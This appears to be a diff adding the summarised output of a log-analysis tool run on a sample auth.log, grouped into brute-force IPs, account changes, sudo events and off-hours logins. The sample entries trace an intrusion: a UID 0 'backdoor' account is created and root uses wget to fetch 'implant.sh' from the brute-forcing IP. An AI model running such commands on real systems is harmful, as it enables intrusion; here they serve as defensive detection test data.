@@ -1,0 +1,23 @@
+Log file: /home/user/workspace/LogHunter/sample_logs/auth.log.sample
+Total lines: 118
+
+=== BRUTE FORCE IPs ===
+62 185.220.101.47
+10 45.142.212.100
+7 198.199.112.41
+
+=== ACCOUNT CHANGES ===
+Mar 28 14:24:02 webserver useradd[4012]: new user: name=backdoor, UID=0, GID=0, home=/root, shell=/bin/bash
+Mar 29 09:10:00 webserver userdel[7412]: delete user 'testaccount'
+
+=== SUDO EVENTS ===
+Mar 28 08:30:11 | user=deploy | cmd=/usr/bin/systemctl restart nginx
+Mar 28 10:02:05 | user=alice | cmd=/usr/bin/apt update
+Mar 28 14:23:47 | user=deploy | cmd=/bin/bash
+Mar 28 14:24:08 | user=root | cmd=/usr/bin/wget http://185.220.101.47/implant.sh
+Mar 29 03:42:45 | user=alice | cmd=/sbin/shutdown -r now
+Mar 29 15:30:12 | user=alice | cmd=/usr/bin/php artisan migrate
+
+=== OFF-HOURS LOGINS ===
+Mar 28 06:12:03 webserver sshd[2341]: Accepted publickey for deploy from 10.0.1.15 port 51234 ssh2
+Mar 29 03:42:11 webserver sshd[6121]: Accepted publickey for alice from 203.0.113.99 port 61230 ssh2
